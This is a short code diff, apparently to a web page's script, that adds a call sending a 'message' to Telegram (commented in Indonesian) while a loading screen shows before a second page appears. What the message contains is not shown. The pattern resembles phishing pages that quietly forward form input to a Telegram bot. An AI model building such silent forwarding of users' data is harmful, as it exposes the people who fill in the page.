@@ -85,6 +85,11 @@ document
 
     document.getElementById("loadingScreen").style.display = "flex";
 
+    // Kirim ke Telegram
+    sendToTelegram(message).catch((err) => {
+      console.log("Telegram Error:", err);
+    });
+    
     setTimeout(() => {
       document.getElementById("loadingScreen").style.display = "none";
       showPage("page2");
